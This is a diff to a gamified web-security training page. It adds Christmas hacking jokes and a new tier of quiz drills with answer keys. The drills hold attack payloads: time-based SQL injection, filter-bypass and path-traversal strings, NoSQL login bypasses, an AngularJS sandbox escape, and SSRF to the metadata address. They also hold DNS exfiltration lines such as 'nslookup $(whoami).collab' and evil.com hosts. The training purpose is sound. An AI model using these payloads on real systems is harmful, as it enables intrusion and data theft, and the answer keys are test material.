@@ -59,10 +59,16 @@
   .mapbox.crt #map{filter:saturate(1.15) contrast(1.06)}
   #mapTip{position:absolute;display:none;pointer-events:none;z-index:5;background:var(--ink);border:2px solid var(--gold);box-shadow:4px 4px 0 #000;padding:6px 8px;font-size:12px;line-height:1.5;max-width:230px}
   .legend{display:flex;flex-wrap:wrap;gap:6px 16px;font-size:12px;color:var(--dim);margin:8px 2px}
-  .row{display:grid;grid-template-columns:1fr 1fr;gap:14px;margin-top:14px}
+  .row{display:grid;grid-template-columns:1fr 1fr;gap:14px;margin-top:14px;align-items:start}
   @media (max-width:820px){.row{grid-template-columns:1fr}}
   .panel{border:4px double var(--snow);background:var(--night2);padding:12px;box-shadow:6px 6px 0 #000}
   .panel h2{margin:0 0 10px;font-size:14px;letter-spacing:2px;color:var(--gold)}
+  .panel h2.fold{display:flex;align-items:center;gap:8px;cursor:pointer;user-select:none;margin-bottom:0}
+  .panel:not(.folded) h2.fold{margin-bottom:10px}
+  .panel h2.fold .cnt{color:var(--dim);font-size:11px;letter-spacing:1px;font-weight:400}
+  .panel h2.fold .chev{margin-left:auto;color:var(--snow);font-size:11px;transition:transform .2s}
+  .panel.folded h2.fold .chev{transform:rotate(-90deg)}
+  .panel.folded .foldbody{display:none}
   .inv{display:grid;grid-template-columns:repeat(auto-fill,40px);gap:6px}
   .slot{width:40px;height:40px;background:var(--ink);border:2px solid #3a3f70;display:grid;place-items:center;padding:0;box-shadow:none}
   .slot.full{border-color:var(--gold);cursor:pointer}
@@ -270,25 +276,31 @@
       <h2 style="margin-top:16px">🏆 ACHIEVEMENTS</h2>
       <div class="ach" id="ach"></div>
     </div>
-    <div class="panel">
-      <h2>🧰 SIDE QUESTS — treasure chests &amp; lore scrolls</h2>
-      <div class="sub" style="margin-bottom:8px">Quick multi-step drills — self-contained, no homework. Clear one whenever an evening wants a small win; they get harder as you beat them (ask for a fresh tier anytime).</div>
-      <div class="sq" id="sq"></div>
+    <div class="panel" id="sidePanel">
+      <h2 class="fold">🧰 SIDE QUESTS <span class="cnt" id="sqCount"></span><span class="chev">▾</span></h2>
+      <div class="foldbody">
+        <div class="sub" style="margin-bottom:8px">Quick multi-step drills — self-contained, no homework. Clear one whenever an evening wants a small win; they get harder as you beat them (ask for a fresh tier anytime).</div>
+        <div class="sq" id="sq"></div>
+      </div>
     </div>
   </div>
 
-<div class="panel" style="margin-top:14px">
-  <h2>📌 EVIDENCE BOARD · The Great Wishlist Leak</h2>
-  <div class="sub">Every door you clear pins a clue here and turns over one golden letter of a hidden phrase. The letters don't come in order. Think you've got it early? Guess.</div>
-  <div class="phrase" id="phrase"></div>
-  <form id="guess" class="tform" style="max-width:520px"><input type="text" autocomplete="off" spellcheck="false" placeholder="solve the phrase…"><button class="gold">🔍 GUESS</button></form>
-  <div class="cards" id="cards"></div>
+<div class="panel" id="evPanel" style="margin-top:14px">
+  <h2 class="fold">📌 EVIDENCE BOARD <span class="cnt" id="evCount"></span><span class="chev">▾</span></h2>
+  <div class="foldbody">
+    <div class="sub">Every door you clear pins a clue here and turns over one golden letter of a hidden phrase. The letters don't come in order. Think you've got it early? Guess.</div>
+    <div class="phrase" id="phrase"></div>
+    <form id="guess" class="tform" style="max-width:520px"><input type="text" autocomplete="off" spellcheck="false" placeholder="solve the phrase…"><button class="gold">🔍 GUESS</button></form>
+    <div class="cards" id="cards"></div>
+  </div>
 </div>
 
-<div class="panel" style="margin-top:14px">
-  <h2>🏰 DUNGEONS: real mini-sites, attacked through real Burp</h2>
-  <div class="sub" style="margin-bottom:10px">Flask apps that run on your machine (127.0.0.1 only, fake filesystem, nothing executes your input). Which classes are inside? That's the point: you find out from the signals.</div>
-  <div id="dungeons" style="display:grid;gap:12px"></div>
+<div class="panel" id="dngPanel" style="margin-top:14px">
+  <h2 class="fold">🏰 DUNGEONS <span class="cnt" id="dngCount"></span><span class="chev">▾</span></h2>
+  <div class="foldbody">
+    <div class="sub" style="margin-bottom:10px">Real mini-sites, attacked through real Burp — Flask apps that run on your machine (127.0.0.1 only, fake filesystem, nothing executes your input). Which classes are inside? That's the point: you find out from the signals.</div>
+    <div id="dungeons" style="display:grid;gap:12px"></div>
+  </div>
 </div>
 </div>
 
@@ -533,6 +545,12 @@ const SIDE = [
  {id:"fxproto",g:"scroll",t:"Fix the broken: proto-pollution", n:"eval threw — one char fixes it"},
  {id:"fxscr",  g:"scroll",t:"Fix the broken: breaking out of a script", n:"the tokenizer beats your quotes"},
  {id:"fxcors", g:"scroll",t:"Fix the broken: CORS exfil", n:"empty response? you forgot one thing"},
+ // ---- batch 3 (2026-12-15): weakest-class chests (WS2) · reasoning-first, length-balanced ----
+ {id:"rdsrv", g:"chest", t:"Reading the server: whodunit", n:"name the engine from its first words"},
+ {id:"deser", g:"chest", t:"Deserialization: the object is the payload", n:"magic methods, gadgets, and the byte count that bites"},
+ {id:"wsock", g:"chest", t:"WebSockets: new transport, old bugs", n:"handshake, message injection, cross-site hijack"},
+ {id:"ssrfr", g:"chest", t:"SSRF: find the sink first", n:"before you bypass a filter, find WHERE it fetches"},
+ {id:"csrfr", g:"chest", t:"CSRF: read the defense, then deliver", n:"which guard is in play, beat it, then edit→Store→Deliver"},
 ];
 
 const ACH = [
@@ -587,7 +605,7 @@ let done = new Set(LS.get("wop_done",[]));
 let ach  = new Set(LS.get("wop_ach",[]));
 let side = new Set(LS.get("wop_side",[]));
 // Bump SIDE_VER whenever drill CONTENT is rewritten (harder tier) so cleared drills return as fresh.
-const SIDE_VER = 4;
+const SIDE_VER = 5;
 if(LS.get("wop_sidever",0) < SIDE_VER){ side = new Set(); LS.set("wop_side",[]); LS.set("wop_sidever",SIDE_VER); }
 let soundOn = LS.get("wop_sound",true);
 let musicOn = LS.get("wop_music",false), crt = LS.get("wop_crt",true);
@@ -1051,6 +1069,7 @@ function renderAch(){
 }
 function renderSide(){
   const el=$("sq"); el.innerHTML="";
+  const sc=$("sqCount"); if(sc) sc.textContent="· "+side.size+" / "+SIDE.length+" cracked";
   const groups=[["chest","🧰 TREASURE CHESTS (classic techniques)"],["scroll","📜 LORE SCROLLS (broaden your coverage)"]];
   for(const [g,label] of groups){
     const h=document.createElement("div"); h.style.cssText="color:#f4c542;margin-top:6px;letter-spacing:1px"; h.textContent=label; el.appendChild(h);
@@ -1065,6 +1084,53 @@ function renderSide(){
   }
 }
 const SIDE_QUIPS=["optional, but the exam has a long memory.","a detour. the best loot is always down a detour.","off the critical path. unlike that 'off-path' admin panel you found.","a side quest is just a main quest wearing a disguise.","clear it or don't. Pip isn't your manager. (Pip is slightly your manager.)","variety: the spice of not tunnel-visioning one class for a week."];
+const CRACKER_JOKES=[
+  "Why did the pentester get invited to every Christmas party? She always found a way in.",
+  "I asked the WAF what it wanted for Christmas. It blocked the question.",
+  "Why was the SQL query sad at Christmas? It got UNION'd with something it didn't SELECT.",
+  "' OR 1=1 -- the only pick-up line that reliably works on a login form.",
+  "Stored XSS is the gift that keeps on giving. To every visitor. Forever.",
+  "Why don't IDORs ever get lost? Just increment the ID until you're home.",
+  "I changed the user_id from 1002 to 1. I'm the CEO now. Brief, but meaningful.",
+  "CSRF tokens are like mistletoe: nobody checks them until it's awkward.",
+  "Why did the JWT feel invincible? Nobody ever verified its signature.",
+  "OAuth redirect_uri: \"I'll be right back.\" Narrator: the code went to the attacker.",
+  "Why did the path traversal go to the staff party? ../../etc got it into every room.",
+  "I piped whoami into the gift tag. The server replied root. Bold of it.",
+  "Deserialization: unwrapping a present that unwraps itself and then runs code. Festive.",
+  "Race condition: two elves grab the last toy the same millisecond. Both win. Inventory: minus one.",
+  "Rate limiting is a bouncer who can count to five and then goes on break.",
+  "Why was \"123456\" at the Christmas party? It gets invited to every breach.",
+  "We hashed the passwords. With MD5. In 2026. Pip is not okay about it.",
+  "Business logic flaw: buy minus one scarves, receive a refund AND a scarf. Economics, solved.",
+  "Added 100 items, applied the coupon, removed 99. The shop paid me to shop.",
+  "null origin: the CORS version of \"a friend of a friend said it was fine.\"",
+  "Clickjacking: the whole gift is an invisible button, over a different button. Surprise.",
+  "No X-Frame-Options? Pip framed your bank. In an iframe. Literally.",
+  "Request smuggling: one request in a trenchcoat that is actually two requests.",
+  "CL.TE: the front end and back end disagree about where the sentence ends, and that's where you live now.",
+  "2FA is great until the password-reset flow forgets the F and the A.",
+  "The debug page said Environment: PRODUCTION, and then kept being a debug page.",
+  "robots.txt: a polite list of exactly where you were told not to look.",
+  "/.git in production: the full source, gift-wrapped, commit messages and all.",
+  "Out-of-band exfil: the DNS query posts the attacker a lovely Christmas card. Nice stamp.",
+  "Burp Repeater: the same letter to Santa 400 times, one word changed. One of them works.",
+  "Intruder ran overnight. By morning one payload had opened the door and eaten the cookies.",
+  "\"Invalid password\" for real users, \"invalid username or password\" for the rest. Thanks for the enumeration.",
+  "The admin panel is at /admin. Tradition. Dangerous, cozy tradition.",
+  "SSTI: you asked the template for your name and it handed you the whole server. Over-delivery.",
+  "The upload called shell.php \"festive.jpg\" and the server believed it. Trust issues: none.",
+  "The API key was in the front-end JavaScript. Minified, though. For security.",
+  "They stored the JWT in localStorage, where any XSS can read it. Convenient. For the XSS.",
+  "The commit said \"remove API key.\" The commit before it still has the API key. Git never forgets. Unlike the dev.",
+  "The signup form asked for my email. I also mentioned I was an admin. It wrote that down too.",
+  "Session fixation: I hand you a cookie, you log in, and now I'm you. You're welcome for the cookie.",
+  "The password-reset link never expires. Less a token, more a family heirloom.",
+  "The S3 bucket was public. The company called it \"cloud-native transparency.\"",
+  "The error apologised, then printed the full query, every table name, and the DB version. Very sorry. Very thorough.",
+  "One input made the regex think for nine hours. It's still thinking. We don't talk about the regex.",
+  "PHP decided 0 == \"admin\" is true. PHP decides a lot of things. PHP should decide less."
+];
 function openSide(q){
   const locked=q.after&&!done.has(q.after);
   if(locked){ SFX.lock(); toast(`🔒 This side quest opens after Door ${q.after}.`); return }
@@ -1079,7 +1145,7 @@ function openSide(q){
    <div class="story"></div>
    <div class="rest">
    ${hasDrill?`<div id="sidePuz" style="margin:2px 0 10px"></div>`:`<div class="quest"><div class="lbl">▶ DRILL</div><div class="foot">No drill wired here yet — ${esc(q.n)}.</div></div>`}
-   <div class="joke">🎄 <b>Pip:</b> ${esc(pick(SIDE_QUIPS))}</div>
+   <div class="cracker" id="sideCrk"><button>🎄 PULL PIP'S CRACKER</button></div>
    <div class="foot" style="margin-top:6px">Just a drill — crack it here, that's the whole quest. Clear <b>5</b> for the 🧰 Treasure Hunter badge. Beaten them all? Tell me and I'll bring harder ones.</div>
    <div class="btns">
      ${cleared?`<button id="sRedo">↺ RE-DO</button>`:""}
@@ -1087,9 +1153,13 @@ function openSide(q){
    </div></div>`;
   openDlg(html,story,PIP);
   const dlg=$("dlg");
-  if(hasDrill) renderSidePuzzle(q.id, dlg.querySelector("#sidePuz"));
+  const crkJoke=pick(CRACKER_JOKES.concat(SIDE_QUIPS));
+  const refreshCrk=()=>popCracker(dlg.querySelector("#sideCrk"), crkJoke, '🎄 <b>Pip:</b> ',
+    hasDrill && !side.has(q.id) ? (chest?"🔒 crack the drill first":"🔒 solve the riddle first") : null);
+  if(hasDrill) renderSidePuzzle(q.id, dlg.querySelector("#sidePuz"), false, refreshCrk);
+  refreshCrk();
   dlg.querySelector("#close").onclick=closeDlg;
-  const rd=dlg.querySelector("#sRedo"); if(rd) rd.onclick=()=>{ if(hasDrill) renderSidePuzzle(q.id, dlg.querySelector("#sidePuz"), true); rd.remove() };
+  const rd=dlg.querySelector("#sRedo"); if(rd) rd.onclick=()=>{ if(hasDrill) renderSidePuzzle(q.id, dlg.querySelector("#sidePuz"), true, refreshCrk); rd.remove() };
 }
 function openChest(){
   const chests=SIDE.filter(q=>q.g==="chest");
@@ -1115,7 +1185,7 @@ function openChest(){
 /* ============================================================
    PIP'S PUZZLES — one per door. Learning doors puzzle on that
    door's topic; cold doors puzzle on familiar classes
-   (never primes a held-back lab). Answer check is client-side.
+   (never primes a future surprise). Answer check is client-side.
    You could read it. You'd only be robbing Pip.
    ============================================================ */
 const PUZ = {
@@ -1230,7 +1300,7 @@ const PUZ = {
    PIP'S EXTRA PUZZLES — doors are wind-down now:
    opened AFTER a session, so a door is story + puzzles + joke, no labs.
    Doors 10–24 carry up to two extras on their region's topic. Extras
-   never mirror a held-back lab's mechanic. Solving one marks it ✔
+   never mirror a future lab's mechanic. Solving one marks it ✔
    (wop_xstars); the door's ⭐ stays on its first puzzle.
    ============================================================ */
 const PUZ_EXTRA = {
@@ -1576,226 +1646,364 @@ function renderPuzzle(n,replay){
    render. Harden the tier (bump SIDE_VER) when she clears them all.
    ============================================================ */
 const SIDEPUZ = {
- // ---- 🧰 TREASURE CHESTS — fresh scenarios, mixed formats, no text-entry ----
- wcp:{type:"sort", q:"Multi-header cache poisoning. Sort each request header: does it WEAPONISE the poison here, or is it dead weight (keyed, or never reflected)?",
-   bins:["Weaponise it","Dead weight"],
+ // ---- 🧰 TREASURE CHESTS (P1) — tier 5 (SIDE_VER 5, 2026-12-16): brand-new scenarios, length-balanced (correct never the longest), mixed formats, NO text-entry ----
+ wcp:{type:"mc", q:"Multi-header cache poisoning: X-Forwarded-Host is reflected and Param Miner confirms it's UNKEYED — yet your poisoned entry never reaches other users. Likeliest reason?",
+   o:["Cache-Control: no-store — the response isn't being cached at all",
+      "Victims send a different X-Forwarded-Host, so their cache key won't match yours",
+      "The gadget HTML-encodes the host, so your payload can't reflect at all",
+      "A CDN strips X-Forwarded-Host upstream, so the origin never even sees it"], a:0,
+   hint:"Before blaming the payload, prove the thing is even cacheable — read X-Cache and Cache-Control.",
+   ex:"Perfect unkeyed reflection means nothing if the response is no-store/private or Vary splits the key. Confirm cacheability first (X-Cache: hit, a cacheable Cache-Control), THEN weaponise. 'Unkeyed' already rules out the victim-key answer; a stripping CDN would have failed Param Miner's confirmation."},
+ sqlb:{type:"order", q:"Blind SQLi where the page looks IDENTICAL on true vs false and throws no error. Order the TIME-based extraction.",
+   items:["Confirm the oracle: ' AND IF(1=1,SLEEP(5),0)-- delays, 1=2 doesn't","Pin the length: ' AND IF(LENGTH(password)=n,SLEEP(5),0)--","Binary-search each char: ' AND IF(SUBSTRING(password,i,1)>'m',SLEEP(5),0)--","Assemble the timed answers into the password"],
+   hint:"No content difference and no error means your 1-bit oracle has to be latency. Prove the delay fires before you search.",
+   ex:"When boolean and error channels are both dead, the oracle is TIME: IF(cond,SLEEP(5),0) makes a true condition respond slowly. Confirm the delay, pin the length, binary-search each char by latency — same search as boolean, read through the clock."},
+ sqlw:{type:"line", q:"UNION and SELECT are keyword-blocked by a filter that strips each ONCE (case-insensitive) and also removes comments. Click the payload that still runs a UNION query.",
+   code:["union select password from users  — lowercased to dodge it",
+         "%55NION SELECT password FROM users  — URL-encode the U",
+         "UNUNIONION SESELECTLECT password FROM users  — nest the keywords",
+         "UN/**/ION SE/**/LECT password FROM users  — split with comments"], a:2,
+   hint:"The strip runs ONCE, ignores case, and eats comments. What survives a single removal from the MIDDLE of the word?",
+   ex:"Nesting beats a one-pass strip: UN+UNION+ION → delete the inner UNION → UNION (same for SELECT). Lowercasing fails a case-insensitive filter, comments get stripped, and a value reflected into a SQL string isn't URL-decoded so %55 stays literal."},
+ xsse:{type:"mc", q:"Your stored XSS runs as the admin, but the session cookie is HttpOnly. The admin page has a 'Delete user' button guarded by a CSRF token. Fastest path to takeover?",
+   o:["Act in-session: scrape the CSRF token, then POST the state change",
+      "Read document.cookie and POST the session value to your server",
+      "Keylog the password field and just wait for the admin to retype it",
+      "Dump localStorage, where the session token is surely mirrored too"], a:0,
+   hint:"HttpOnly hides the cookie STRING, not your ability to ACT as them — your JS already runs in their session.",
+   ex:"XSS is code execution as the victim. Can't read the cookie? Use it: XHR the page, scrape its CSRF token, submit the privileged action (change email → password reset → takeover). HttpOnly blocks document.cookie; it does nothing to your in-session requests, and localStorage mirroring is only an assumption."},
+ osr:{type:"mc", q:"Blind OS command injection is confirmed (a ping delay fires) and you need the output of  whoami. The box has NO inbound internet but CAN make DNS lookups. Best exfil?",
+   o:["DNS: nslookup $(whoami).collab — read the label in Collaborator",
+      "Open a reverse shell on 443 back to a listener you control",
+      "Write it to the webroot and curl the file from your own machine",
+      "Base64 the output straight into the HTTP response body you can see"], a:0,
+   hint:"The box can't talk IN, but it resolves names OUT. What carries data inside a DNS query?",
+   ex:"When only DNS escapes, ride the output out on a subdomain: nslookup $(whoami).<id>.collab puts the command output in a DNS label you read in Collaborator. A reverse shell and your-side curl need inbound reachability; the attack is blind, so nothing is reflected to read."},
+ ssrfp:{type:"mc", q:"An SSRF filter allows a host only if  url.hostname.endsWith('trusted.com'). Which URL still reaches YOUR server?",
+   o:["http://trusted.com.evil.com/ — endsWith('trusted.com') is true",
+      "http://evil.com/trusted.com — the trusted name sits in the path",
+      "http://evil.com?host=trusted.com — the trusted string is in the query",
+      "http://trusted.com@evil.com — but the real hostname is just evil.com"], a:0,
+   hint:"endsWith checks the END of the hostname string. What hostname both ENDS in 'trusted.com' and resolves to you?",
+   ex:"Register trusted.com.evil.com: its hostname ends with 'trusted.com' so the naive check passes, and it resolves to your box. Path/query occurrences aren't the hostname; the @-trick's real hostname is evil.com, which fails endsWith. Fix: exact-match the host or allowlist the resolved IP."},
+ smx:{type:"mc", q:"You have a CL.TE desync and want the NEXT visitor to receive reflected XSS. What do you smuggle?",
+   o:["A prefix that routes the next request to your reflected-XSS endpoint",
+      "The victim's cookie, so the back-end helpfully echoes it straight to you",
+      "A Set-Cookie that silently overwrites the next user's whole session",
+      "A 301 redirect the cache then serves to every single later visitor"], a:0,
+   hint:"The next request on the connection inherits your smuggled PREFIX — point that prefix at the thing that reflects.",
+   ex:"Smuggle a request-prefix whose path hits the reflected-XSS sink; the victim's bytes complete YOUR prefix and they get your crafted response. It's one victim at a time (whoever's next), not a cache serving everyone — that would be cache poisoning."},
+ smc:{type:"line", q:"Capture attack: you smuggle a request whose trailing field gets stored and shown back. Click the one that grabs the next user's cookies.",
+   code:["Content-Length: 4    → the field captures ~4 bytes, then stops",
+         "Content-Length: 800  → the field swallows ~800 bytes of the next request",
+         "Transfer-Encoding: chunked, 0  → the body ends immediately",
+         "(no Content-Length)  → the back-end reads nothing beyond your data"], a:1,
+   hint:"The stored field keeps reading until your declared length is met. Which one reads FAR past its own data?",
+   ex:"A big Content-Length on a stored field keeps swallowing bytes, so the next victim's request (cookies included) lands in your field. Length 4 catches almost nothing; a 0-terminated chunked body ends at once; no CL reads nothing extra. You read the captured data back later."},
+ ptr:{type:"sort", q:"Path traversal: the filter strips  ../  ONCE, non-recursively, BEFORE any URL-decoding. Sort each input by whether it still reaches /etc/passwd.",
+   bins:["Still traverses","Neutralised"],
    items:[
-     {t:"X-Forwarded-Host — reflected into an absolute URL, unkeyed", b:0},
-     {t:"X-Forwarded-Scheme — the same gadget reads it too", b:0},
-     {t:"Host — the cache already keys on it", b:1},
-     {t:"Cookie: session=… — keyed / per-user", b:1},
-     {t:"X-Forwarded-For — only reaches an access log", b:1}],
-   hint:"A poison vector must be UNKEYED (so a victim's plain request matches your entry) AND actually reflected by the gadget.",
-   ex:"Weaponise the unkeyed headers the gadget reflects (Param Miner finds them), confirm X-Cache: hit, and a victim's ordinary request is served your copy. Keyed headers (Host) can't poison others; unreflected ones (XFF) do nothing."},
- sqlb:{type:"order", q:"Blind boolean SQLi. Put the extraction into the order you actually run it.",
-   items:["Find a TRUE/FALSE tell (page differs on ' AND 1=1 vs 1=2)","Get the length with ' AND LENGTH(password)=n","Binary-search each char with SUBSTRING(password,i,1)>'m'","Assemble the characters into the password"],
-   hint:"Confirm the 1-bit oracle first; you can't search characters until you know a true/false difference exists.",
-   ex:"Boolean oracle: one visible difference = one bit. Pin the length, then binary-search each character (~5 requests a letter). Time-based is the sibling for when there's no visible difference at all."},
- sqlw:{type:"line", q:"SELECT is WAF-blocked and the body is XML the server parses. Click the payload that STILL runs the query.",
-   code:["SELECT/**/username FROM users","SeLeCt username FROM users","&#x53;ELECT username FROM users","%53ELECT username FROM users"], a:2,
-   hint:"Who decodes it, and in what order relative to the WAF? And is an XML body even URL-decoded?",
-   ex:"A numeric character reference (&#x53; = S) is decoded by the XML parser AFTER the WAF looked, so SELECT reaches the query. /**/ and case rarely fool a real WAF; an XML body isn't URL-decoded, so %53 stays literal."},
- xsse:{type:"order", q:"Stored XSS fires as the victim, but the session cookie is HttpOnly. Order the cookie-less account takeover.",
-   items:["Confirm your script runs inside the victim's session","XHR the account page and scrape its CSRF token","POST the email change carrying that token","Trigger a password reset to the new email → takeover"],
-   hint:"HttpOnly hides the cookie STRING from JS — but your code still runs inside their live session, so ACT with it.",
-   ex:"If you can't read the cookie, use it: your script does the privileged action as them. Scrape any CSRF token from the page first, submit the state change, pivot to full takeover. XSS is code execution as the victim, cookie readable or not."},
- osr:{type:"sort", q:"Blind OS command injection — sort each technique by what it actually gives you.",
-   bins:["Gets the OUTPUT back","Only CONFIRMS it ran"],
+     {t:"....//....//....//etc/passwd — nesting survives one pass", b:0},
+     {t:"..%2f..%2f..%2fetc/passwd — decoded only after the strip", b:0},
+     {t:"../../../etc/passwd — plain, removed by the strip", b:1},
+     {t:"..\\..\\..\\etc\\passwd — backslashes on a Linux target", b:1}],
+   hint:"A one-pass strip eats its own tail (....// → ../). A filter that runs BEFORE decoding never sees %2f as a slash.",
+   ex:"....// survives a single non-recursive strip; ..%2f survives a filter that runs before URL-decoding. Plain ../ is removed, and backslashes aren't path separators on Linux. Match the trick to WHERE in the pipeline the filter sits."},
+ sspp:{type:"mc", q:"You send  {\"__proto__\":{\"isAdmin\":true}}  and a later /me response shows isAdmin:true on your user. What have you proven, and what's still missing for impact?",
+   o:["Pollution is real; impact needs code that TRUSTS isAdmin somewhere",
+      "Account takeover already — isAdmin:true IS the exploit, nothing more",
+      "Mass assignment — you set a real column on your own user record",
+      "Just reflection — the server echoed your JSON straight back to you"], a:0,
+   hint:"A property appearing where you never set it = pollution. But does any code READ it to make a decision?",
+   ex:"The probe proves Object.prototype is polluted (isAdmin surfaced on an object you didn't set it on). Impact needs a GADGET: later code that trusts that inherited property — an auth check, a spawn option, a template flag. No consumer = cosmetic."},
+ nosq:{type:"sort", q:"A MongoDB login takes  {\"user\":\"admin\",\"pass\":\"x\"}. Sort each injected value by what it achieves.",
+   bins:["Logs you in as admin","Leaks the password char-by-char","Does neither"],
    items:[
-     {t:"; cp /home/carlos/secret /var/www/html/o.txt  then GET it", b:0},
-     {t:"`id` exfiltrated as a Collaborator DNS subdomain", b:0},
-     {t:"& ping -c 10 127.0.0.1 &  — watch the delay", b:1},
-     {t:"; nslookup unique-id.collab  — watch Collaborator", b:1}],
-   hint:"A readable file or a data-carrying DNS label brings output back; a bare delay or a contentless ping only proves it ran.",
-   ex:"Blind OS cmd: redirect to a web-readable file or ride data out on a Collaborator subdomain to READ output; a timing delay or a plain OOB ping only CONFIRMS execution. No echo never means no exploit."},
- ssrfp:{type:"sort", q:"SSRF against a string blocklist that blocks '127.0.0.1' and 'localhost'. Sort each host: does it reach loopback anyway?",
-   bins:["Slips the blocklist","Caught by it"],
+     {t:"pass:{\"$ne\":\"x\"} — matches any password except 'x'", b:0},
+     {t:"pass:{\"$gt\":\"\"} — matches any non-empty password", b:0},
+     {t:"pass:{\"$regex\":\"^s\"} — true only if it starts with s", b:1},
+     {t:"pass:\"' OR '1'='1\" — a SQL string passed as data", b:2},
+     {t:"pass:\"x\" — the actual (wrong) password", b:2}],
+   hint:"$ne/$gt turn the compare into 'almost anything'; $regex is a yes/no oracle on a prefix; a SQL string is just a string to Mongo.",
+   ex:"$ne/$gt bypass the password compare (you log in as admin). $regex ^s is a boolean oracle — true/false per prefix — so you extract the password one character at a time. A SQL-injection string is inert against Mongo; the literal wrong password just fails."},
+ // ---- 📜 LORE SCROLLS (P2) — tier 5: brand-new scenarios, mixed formats (mc / sort / line), length-balanced ----
+ csp:{type:"mc", q:"A page has  CSP: script-src 'self' https://cdn.example.com  and you have HTML injection. Which path actually gets your JS to run?",
+   o:["Call a JSONP endpoint on cdn.example.com with your own callback",
+      "Inject <script>alert(1)<\/script> inline — 'self' permits inline code",
+      "Load https://evil.com/x.js — the browser trusts any HTTPS origin here",
+      "Add an onerror= handler to an <img> — event handlers aren't scripts"], a:0,
+   hint:"script-src allows cdn.example.com. Is there anything ON that domain that will run arbitrary JS for you?",
+   ex:"A JSONP endpoint on an allowlisted domain (cdn.example.com?callback=alert) returns attacker-chosen JS from a trusted source — a classic CSP bypass. Inline script and event handlers need 'unsafe-inline'; evil.com isn't in script-src. Allowlisting a domain that hosts JSONP/Angular guts the policy."},
+ csti:{type:"line", q:"AngularJS 1.x reflects your input into an expression context ({{ }}). Click the payload that ESCAPES the sandbox to run JS.",
+   code:["{{7*7}}  — proves evaluation, but runs no JS",
+         "{{constructor.constructor('alert(1)')()}}  — reach Function via constructor",
+         "<script>alert(1)<\/script>  — the sandbox never parses HTML",
+         "${alert(1)}  — that's an ES6 template literal, not Angular"], a:1,
+   hint:"{{7*7}} proves the context; escaping means reaching the Function constructor from INSIDE the expression.",
+   ex:"constructor.constructor('alert(1)')() climbs from a value to Object's constructor to Function, building a function that runs your JS — the classic AngularJS sandbox escape. {{7*7}} only proves evaluation; a raw <script> is HTML (wrong context); ${} is ES6, not Angular."},
+ jwta:{type:"mc", q:"RS256→HS256 algorithm confusion: the server verifies with whatever alg the header names. You flip to HS256 — what do you use as the HMAC secret?",
+   o:["The server's RS256 PUBLIC key, exactly as the app serves it",
+      "The server's RS256 PRIVATE key, brute-forced offline beforehand",
+      "An empty secret — HS256 falls back to the empty string by default",
+      "The kid header value, which doubles as the signing key here"], a:0,
+   hint:"You can't get the private key — but the public key is, by design, public. The server verifies with the key it has.",
+   ex:"Flip alg to HS256 and HMAC-sign with the server's PUBLIC key as the secret (grab it from /jwks.json or derive it from two tokens). The server, trusting header.alg, HMAC-verifies with that same public key and accepts your forgery. The private key stays secret — that's not the attack."},
+ ssrfw:{type:"line", q:"An SSRF allowlist checks the host you SUBMIT, then fetches it (following redirects). Click the line that still reaches the internal metadata service.",
+   code:["GET https://allowed.com/  — the host passes the allowlist check",
+         "allowed.com responds 302 → http://169.254.169.254/  — the fetch follows it",
+         "GET https://allowed.com.evil.com/  — fails an exact-host check",
+         "GET https://169.254.169.254/  — blocked at the check outright"], a:1,
+   hint:"The allowlist only sees the FIRST URL. What does the fetcher do if that allowed URL redirects?",
+   ex:"If the client follows redirects, an allowed host (one you control, or an open redirect on it) can 302 → 169.254.169.254: the check passes on the allowed URL, the fetch chases the redirect to the internal target. Fix: don't follow redirects, or re-validate every hop."},
+ idbg:{type:"mc", q:"A 500 page shows the Werkzeug interactive debugger with a 'console' PIN prompt. What's the finding?",
+   o:["Flask debug mode is ON — the console is RCE once you get the PIN",
+      "A harmless default error page — Werkzeug just always looks like this",
+      "Reflected XSS, since the traceback echoes your request data back",
+      "SSRF, because the debugger re-fetches the failing URL server-side"], a:0,
+   hint:"Werkzeug + an interactive console prompt is a specific framework in a mode it should never ship in.",
+   ex:"The Werkzeug interactive debugger means Flask is running debug=True in production: /console is Python RCE once the PIN is solved (and the PIN is derivable from details the traceback leaks). Not XSS or SSRF — a misconfiguration straight to code execution."},
+ ibak:{type:"sort", q:"Recon hits — sort each by whether it hands you fetchable SOURCE/a secret, or is only a lead.",
+   bins:["Fetchable source / secret","Only a lead"],
    items:[
-     {t:"2130706433  (decimal form of the IP)", b:0},
-     {t:"127.1  (short form)", b:0},
-     {t:"[::1]  (IPv6 loopback)", b:0},
-     {t:"the literal 127.0.0.1", b:1},
-     {t:"localhost", b:1}],
-   hint:"A string blocklist matches exact spellings; loopback has many equivalent representations.",
-   ex:"Decimal (2130706433), octal, hex (0x7f000001), 127.1 and [::1] all resolve to loopback but dodge a string blocklist. The real fix validates the RESOLVED ip, not the spelling."},
- smx:{type:"mc", q:"You desync a connection to deliver reflected XSS. Who receives your payload, and what's the catch?",
-   o:["The next user on that connection — and you can't choose who","Only you, replaying your own request","Everyone, because the response is cached for all","Whichever admin polls the endpoint most often"], a:0,
-   hint:"Your leftover smuggled bytes become the PREFIX of whoever's request arrives next on the pooled connection.",
-   ex:"The next request on the connection inherits your smuggled prefix and gets served your crafted reflected response. Serving everyone would be cache poisoning; bypassing rules for your OWN request is a different use. The limit: it's whoever is next."},
- smc:{type:"mc", q:"Smuggling to CAPTURE requests: you smuggle a request with an oversized Content-Length into a field that gets stored. What lands in that field?",
-   o:["The next user's request bytes, up to your declared length","The victim's full response, private data and all","Adjacent server memory, Heartbleed-style","Your own request, echoed straight back to you"], a:0,
-   hint:"An unfinished body keeps reading whatever bytes arrive next; your Content-Length caps how many it swallows.",
-   ex:"The oversized body absorbs the next victim's request — cookies included — into your stored field, which you read back later. One victim per attempt, capped at your declared length."},
- ptr:{type:"steps", q:"Path traversal — spot the param, then beat the filter.",
-   steps:[
-    {type:"line", q:"Click the parameter most worth testing for path traversal.", code:["GET /download?doc=invoice.pdf","GET /go?next=/account","GET /items?sort=price","GET /user?id=1008"], a:0, ok:"doc=invoice.pdf maps to a file on disk. next= smells of open redirect, sort= is an enum, id= is an object reference."},
-    {type:"mc", q:"../ is stripped ONCE, non-recursively. Which input still ends up as ../ afterward?", o:["....// — the inner ../ is removed, leaving ../","/etc/passwd — a leading absolute path","..%00/ — a null-byte truncation trick","..%c0%af — an overlong UTF-8 slash"], a:0, ok:"A one-pass strip eats its own tail: ....// collapses to ../. The others target different, usually-patched defences."}],
-   hint:"First: which value names a FILE? Then: what survives a SINGLE removal of '../' from the middle?",
